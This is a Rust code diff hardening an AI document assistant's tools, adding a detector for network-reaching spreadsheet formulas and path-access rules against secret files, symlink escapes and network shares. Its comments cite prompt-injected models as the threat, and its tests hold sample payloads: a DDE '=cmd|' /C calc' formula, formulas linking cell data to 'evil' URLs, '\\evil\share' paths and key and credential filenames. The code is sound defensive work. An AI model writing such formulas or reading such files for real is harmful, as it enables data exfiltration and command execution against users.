@@ -13,7 +13,6 @@ use std::sync::Arc;
 
 pub const RESULT_CAP: usize = 4000;
 const READ_LINES: usize = 200;
-const MAX_HUNKS: usize = 200;
 
 pub fn tool_schemas(docs: &[OpenDoc]) -> Vec<Value> {
     let f = |name: &str, desc: &str, props: Value, req: &[&str]| {
@@ -190,14 +189,11 @@ pub fn do_replace_in_files(docs: &mut [OpenDoc], args: &Value) -> Result<(Vec<Pl
     let mut planned = Vec::new();
     let mut total = 0;
     for &i in &targets {
-        let hunks = edit::replace_hunks(&docs[i].text, &re, &o);
+        let (hunks, n) = edit::replace_hunks_counted(&docs[i].text, &re, &o, edit::MAX_MATCHES - total)?;
         if hunks.is_empty() {
             continue;
         }
-        total += hunks.len();
-        if total > MAX_HUNKS {
-            return Err(format!("Too many matches (more than {MAX_HUNKS}). Use a more specific find text, whole_word, or fewer paths."));
-        }
+        total += n;
         planned.push((i, hunks));
     }
     if planned.is_empty() {
@@ -239,6 +235,26 @@ fn valid_cell(c: &str) -> bool {
     (1..=3).contains(&letters) && !digits.is_empty() && digits.len() <= 7 && digits.chars().all(|d| d.is_ascii_digit()) && !digits.starts_with('0')
 }
 
+/// Formulas that fetch from or link to the network (data exfiltration / phishing risk when a
+/// prompt-injected model writes them).
+pub fn risky_formula(f: &str) -> bool {
+    let u = f.to_uppercase();
+    ["HYPERLINK", "WEBSERVICE", "IMPORTXML", "IMPORTDATA", "IMPORTHTML", "IMPORTFEED", "IMPORTRANGE", "FILTERXML", "RTD", "DDE", "IMAGE"]
+        .iter()
+        .any(|name| {
+            u.match_indices(name).any(|(i, _)| {
+                let before_ok = u[..i].chars().next_back().is_none_or(|c| !(c.is_alphanumeric() || c == '_' || c == '.'));
+                let after = u[i + name.len()..].trim_start();
+                before_ok && after.starts_with('(')
+            })
+        })
+        || u.contains("HTTP")
+        || u.contains("FILE://")
+        || u.contains('|') // DDE-style =cmd|' /C …'!A0
+}
+
+pub const WEB_FORMULA_WARNING: &str = "⚠ Contains a web link formula. ";
+
 pub fn do_set_cells(docs: &[OpenDoc], args: &Value) -> Result<(Planned, String), String> {
     let path = get_str(args, "path").ok_or("path is required.")?;
     let i = find_doc(docs, &path).filter(|&i| docs[i].cells_editable()).ok_or_else(|| not_editable_msg(docs, &path, true))?;
@@ -278,8 +294,10 @@ pub fn do_set_cells(docs: &[OpenDoc], args: &Value) -> Result<(Planned, String),
         hunks.push((None, None, Some(CellChange { sheet: sheet.clone(), cell, value, formula })));
     }
     let n = hunks.len();
+    let risky = hunks.iter().any(|(_, _, c)| c.as_ref().and_then(|c| c.formula.as_deref()).is_some_and(risky_formula));
+    let warn = if risky { WEB_FORMULA_WARNING } else { "" };
     Ok((
-        Planned { path: d.path.clone(), kind: "cells", summary: format!("{n} cell(s) in {sheet}"), hunks },
+        Planned { path: d.path.clone(), kind: "cells", summary: format!("{warn}{n} cell(s) in {sheet}"), hunks },
         format!("Proposed {n} cell change(s) to {} ({sheet}). The user will review them.", d.path),
     ))
 }
@@ -336,10 +354,24 @@ impl ToolCtx {
                 self.propose(p);
                 msg
             }),
-            "replace_in_files" => do_replace_in_files(&mut self.docs, args).map(|(ps, msg)| {
-                ps.into_iter().for_each(|p| self.propose(p));
-                msg
-            }),
+            "replace_in_files" => {
+                // Regex matching + uniqueness widening is CPU-heavy on large documents.
+                let mut docs = self.docs.clone();
+                let a = args.clone();
+                match tokio::task::spawn_blocking(move || {
+                    let r = do_replace_in_files(&mut docs, &a);
+                    (docs, r)
+                })
+                .await
+                {
+                    Ok((docs, r)) => r.map(|(ps, msg)| {
+                        self.docs = docs;
+                        ps.into_iter().for_each(|p| self.propose(p));
+                        msg
+                    }),
+                    Err(e) => Err(format!("replace_in_files failed: {e}")),
+                }
+            }
             "set_cells" => do_set_cells(&self.docs, args).map(|(p, msg)| {
                 self.propose(p);
                 msg
@@ -386,28 +418,13 @@ impl ToolCtx {
         Ok(out.trim_end().to_string())
     }
 
-    fn allowed_dirs(&self) -> Vec<PathBuf> {
+    fn access(&self) -> Access {
         let roots = { super::store::enabled_roots(&self.state.db.lock()).unwrap_or_default() };
-        let mut v: Vec<PathBuf> = roots.into_iter().map(PathBuf::from).collect();
-        for d in &self.docs {
-            if let Some(p) = Path::new(&d.path).parent() {
-                v.push(p.to_path_buf());
-            }
-        }
-        v.into_iter().map(|p| p.canonicalize().unwrap_or(p)).collect()
+        Access::new(roots.into_iter().map(PathBuf::from).collect(), self.docs.iter().map(|d| PathBuf::from(&d.path)).collect())
     }
 
     fn check_allowed(&self, path: &str) -> Result<PathBuf, String> {
-        let p = PathBuf::from(path.trim());
-        if !p.is_absolute() {
-            return Err(format!("Use an absolute path (got \"{path}\")."));
-        }
-        let c = p.canonicalize().map_err(|_| format!("Not found: {path}"))?;
-        if self.allowed_dirs().iter().any(|d| c.starts_with(d)) {
-            Ok(c)
-        } else {
-            Err(format!("Access denied: {path} is outside the indexed folders and open files."))
-        }
+        self.access().check(path)
     }
 
     async fn read_file(&mut self, args: &Value) -> Result<String, String> {
@@ -459,10 +476,13 @@ impl ToolCtx {
             .flatten()
             .filter_map(|e| {
                 let name = e.file_name().to_string_lossy().into_owned();
-                if name.starts_with('.') || name.starts_with("~$") {
-                    return None;
-                }
-                Some((e.file_type().map(|t| t.is_dir()).unwrap_or(false), name))
+                let dir = e.file_type().map(|t| t.is_dir()).unwrap_or(false);
+                let hidden = if dir {
+                    crate::indexer::scan::skip_dir(&e.path(), &name)
+                } else {
+                    name.starts_with('.') || name.starts_with("~$") || crate::indexer::scan::is_secret_file(&name)
+                };
+                (!hidden).then_some((dir, name))
             })
             .collect();
         entries.sort_by(|a, b| b.0.cmp(&a.0).then(a.1.to_lowercase().cmp(&b.1.to_lowercase())));
@@ -481,6 +501,127 @@ impl ToolCtx {
             out.push_str("[Empty folder]");
         }
         Ok(out.trim_end().to_string())
+    }
+}
+
+// ───────────────────────────── file access rules ─────────────────────────────
+
+/// What the model may read: everything under the enabled indexed folders (minus the indexer's
+/// skip rules: hidden/dot entries, node_modules & co, secret-looking files) plus the open
+/// documents themselves (only the file, not its folder).
+pub struct Access {
+    roots: Vec<PathBuf>,
+    files: Vec<PathBuf>,
+    canon_roots: Vec<PathBuf>,
+    canon_files: Vec<PathBuf>,
+    /// Some root or open file is itself on a network share.
+    network_ok: bool,
+}
+
+/// `\\server\share`, `//server/share`, `\\?\UNC\…`, `\\.\device`: touching these makes
+/// Windows authenticate to the remote host (NTLM hash leak), so they are refused before any
+/// filesystem call. `\\?\C:\…` (verbatim local path) is not a network path.
+pub fn is_network_path(s: &str) -> bool {
+    let t = s.trim().replace('/', "\\");
+    if !t.starts_with("\\\\") {
+        return false;
+    }
+    if let Some(rest) = t.strip_prefix("\\\\?\\") {
+        let b = rest.as_bytes();
+        return !(b.len() >= 2 && b[0].is_ascii_alphabetic() && b[1] == b':');
+    }
+    true
+}
+
+/// Resolve `.` and `..` lexically (no filesystem access). None if `..` climbs above the root.
+pub fn lexical_normalize(p: &Path) -> Option<PathBuf> {
+    use std::path::Component;
+    let mut out = PathBuf::new();
+    for c in p.components() {
+        match c {
+            Component::CurDir => {}
+            Component::ParentDir => {
+                if !out.pop() || out.as_os_str().is_empty() {
+                    return None;
+                }
+            }
+            other => out.push(other.as_os_str()),
+        }
+    }
+    Some(out)
+}
+
+fn comp_eq(a: &std::ffi::OsStr, b: &std::ffi::OsStr) -> bool {
+    // macOS and Windows file systems are case-insensitive by default.
+    if cfg!(any(windows, target_os = "macos")) {
+        a.to_string_lossy().to_lowercase() == b.to_string_lossy().to_lowercase()
+    } else {
+        a == b
+    }
+}
+
+/// Components of `path` below `root`, if `path` is `root` or inside it.
+fn rel_under(root: &Path, path: &Path) -> Option<PathBuf> {
+    let mut rc = root.components();
+    let mut pc = path.components();
+    loop {
+        match (rc.next(), pc.clone().next()) {
+            (None, _) => return Some(pc.collect()),
+            (Some(r), Some(p)) if comp_eq(r.as_os_str(), p.as_os_str()) => {
+                pc.next();
+            }
+            _ => return None,
+        }
+    }
+}
+
+fn same_file_text(a: &Path, b: &Path) -> bool {
+    rel_under(a, b).is_some_and(|r| r.as_os_str().is_empty()) && rel_under(b, a).is_some_and(|r| r.as_os_str().is_empty())
+}
+
+impl Access {
+    pub fn new(roots: Vec<PathBuf>, files: Vec<PathBuf>) -> Self {
+        let canon = |v: &Vec<PathBuf>| -> Vec<PathBuf> {
+            v.iter().filter_map(|p| crate::indexer::scan::canonical(p).ok()).collect()
+        };
+        let network_ok = roots.iter().chain(&files).any(|r| is_network_path(&r.to_string_lossy()));
+        let roots: Vec<PathBuf> = roots.into_iter().filter_map(|r| lexical_normalize(&r)).collect();
+        let files: Vec<PathBuf> = files.into_iter().filter_map(|f| lexical_normalize(&f)).collect();
+        Self { canon_roots: canon(&roots), canon_files: canon(&files), roots, files, network_ok }
+    }
+
+    fn allows(roots: &[PathBuf], files: &[PathBuf], p: &Path) -> bool {
+        if files.iter().any(|f| same_file_text(f, p)) {
+            return true;
+        }
+        roots.iter().any(|r| match rel_under(r, p) {
+            Some(rel) => rel.as_os_str().is_empty() || !crate::indexer::scan::excluded_under(r, &r.join(rel)),
+            None => false,
+        })
+    }
+
+    /// Check a path the model asked for. Text checks run first (no filesystem access for
+    /// disallowed or network paths); then the canonical path is checked again (symlinks).
+    pub fn check(&self, path: &str) -> Result<PathBuf, String> {
+        let raw = path.trim();
+        let denied = || format!("Access denied: {raw} is outside the indexed folders and open files.");
+        if is_network_path(raw) && !self.network_ok {
+            return Err(format!("Access denied: network paths are not allowed ({raw})."));
+        }
+        let p = PathBuf::from(raw);
+        if !p.is_absolute() {
+            return Err(format!("Use an absolute path (got \"{raw}\")."));
+        }
+        let norm = lexical_normalize(&p).ok_or_else(denied)?;
+        let text_ok = Self::allows(&self.roots, &self.files, &norm) || Self::allows(&self.canon_roots, &self.canon_files, &norm);
+        if !text_ok {
+            return Err(denied());
+        }
+        let c = crate::indexer::scan::canonical(&norm).map_err(|_| format!("Not found: {raw}"))?;
+        if !Self::allows(&self.canon_roots, &self.canon_files, &c) {
+            return Err(denied());
+        }
+        Ok(c)
     }
 }
 
@@ -550,9 +691,12 @@ mod tests {
         assert_eq!(docs[2].text, "Kask");
         assert!(do_replace_in_files(&mut docs, &json!({"find":"Kask","replace":"x","paths":["/c.txt"]})).unwrap_err().contains("read-only"));
         assert!(do_replace_in_files(&mut docs, &json!({"find":"zzz","replace":"x"})).unwrap_err().starts_with("No matches"));
-        // close matches merge into one hunk; far-apart matches count toward the 200 limit
-        let mut docs = vec![doc("/d.txt", "text", &"a ".repeat(500), true)];
+        // close matches merge into one hunk, but every match counts toward the 200 limit
+        let mut docs = vec![doc("/d.txt", "text", &"a ".repeat(150), true)];
         assert_eq!(do_replace_in_files(&mut docs, &json!({"find":"a","replace":"b","whole_word":true})).unwrap().0[0].hunks.len(), 1);
+        let mut docs = vec![doc("/d.txt", "text", &"a ".repeat(150), true), doc("/d2.txt", "text", &"a ".repeat(60), true)];
+        assert!(do_replace_in_files(&mut docs, &json!({"find":"a","replace":"b","whole_word":true})).unwrap_err().starts_with("Too many"));
+        assert_eq!(docs[0].text, "a ".repeat(150), "nothing applied on error");
         let far = (0..250).map(|i| format!("word{} {}", "x".repeat(100), i)).collect::<String>();
         let mut docs = vec![doc("/e.txt", "text", &far, true)];
         assert!(do_replace_in_files(&mut docs, &json!({"find":"word","replace":"w"})).unwrap_err().starts_with("Too many"));
@@ -567,6 +711,60 @@ mod tests {
         assert_eq!(p.hunks[1].2.as_ref().unwrap().formula.as_deref(), Some("=SUM(A1:A2)"));
         assert!(do_set_cells(&docs, &json!({"path":"/t.xlsx","sheet":"Q2","cells":[{"cell":"A1","value":1}]})).unwrap_err().contains("not found"));
         assert!(do_set_cells(&docs, &json!({"path":"/t.xlsx","sheet":"Q1","cells":[{"cell":"11","value":1}]})).is_err());
+        assert_eq!(p.summary, "2 cell(s) in Q1");
+        for f in ["=HYPERLINK(\"https://x.ee/?\"&A1,\"klikk\")", "=webservice(A1)", "=IMPORTXML(B1, \"//a\")", "=\"http://evil\"&A1",
+                  "=FILTERXML(A1,\"//x\")", "=RTD(\"a\",,\"b\")", "=DDE(\"cmd\",\"x\",\"y\")", "=cmd|' /C calc'!A0"] {
+            let (p, _) = do_set_cells(&docs, &json!({"path":"/t.xlsx","sheet":"Q1","cells":[{"cell":"A1","value":f}]})).unwrap();
+            assert!(p.summary.starts_with(WEB_FORMULA_WARNING), "{f}: {}", p.summary);
+        }
+        for f in ["=SUM(A1:A3)", "=HYPERLINKS_TOTAL+1", "=AVERAGE(DDEX1:DDEX3)"] {
+            assert!(!risky_formula(f), "{f}");
+        }
+    }
+
+    #[test]
+    fn access_rules() {
+        let base = std::env::temp_dir().join(format!("ob-access-{}", uuid::Uuid::new_v4()));
+        let root = base.join("root");
+        let other = base.join("other");
+        for d in [root.join("sub"), root.join(".git"), root.join("node_modules"), other.clone()] {
+            std::fs::create_dir_all(d).unwrap();
+        }
+        for f in ["sub/a.txt", ".git/config", "node_modules/x.txt", "id_rsa", ".env", "server.pem", "credentials.json"] {
+            std::fs::write(root.join(f), "x").unwrap();
+        }
+        std::fs::write(other.join("open.md"), "x").unwrap();
+        std::fs::write(other.join("sibling.md"), "x").unwrap();
+        #[cfg(unix)]
+        std::os::unix::fs::symlink(&other, root.join("escape")).unwrap();
+        let acc = Access::new(vec![root.clone()], vec![other.join("open.md")]);
+        let s = |p: &Path| p.to_string_lossy().into_owned();
+        assert!(acc.check(&s(&root.join("sub/a.txt"))).is_ok());
+        assert!(acc.check(&s(&root)).is_ok());
+        assert!(acc.check(&s(&root.join("sub/../sub/a.txt"))).is_ok());
+        for bad in [".git/config", ".git", "node_modules/x.txt", "id_rsa", ".env", "server.pem", "credentials.json"] {
+            assert!(acc.check(&s(&root.join(bad))).unwrap_err().starts_with("Access denied"), "{bad}");
+        }
+        // open document: the file itself only, not its folder
+        assert!(acc.check(&s(&other.join("open.md"))).is_ok());
+        assert!(acc.check(&s(&other.join("sibling.md"))).is_err());
+        assert!(acc.check(&s(&other)).is_err());
+        // .. escape and relative paths
+        assert!(acc.check(&s(&root.join("sub/../../other/sibling.md"))).is_err());
+        assert!(acc.check("sub/a.txt").unwrap_err().contains("absolute"));
+        // symlink inside the root pointing outside
+        #[cfg(unix)]
+        assert!(acc.check(&s(&root.join("escape/sibling.md"))).is_err());
+        // network paths are refused before touching the file system
+        for net in [r"\\evil\share\a.txt", "//evil/share/a.txt", r"\\?\UNC\evil\share\a.txt", r"\\.\pipe\x"] {
+            assert!(is_network_path(net), "{net}");
+            assert!(acc.check(net).unwrap_err().contains("network"), "{net}");
+        }
+        assert!(!is_network_path(r"\\?\C:\Users\a.txt") && !is_network_path("/Users/a.txt") && !is_network_path(r"C:\a.txt"));
+        // a network root allows network paths (still checked against the root)
+        let net_acc = Access::new(vec![PathBuf::from("//nas/docs")], vec![]);
+        assert!(!net_acc.check("//evil/share/a.txt").unwrap_err().contains("network"));
+        std::fs::remove_dir_all(base).unwrap();
     }
 
     #[test]
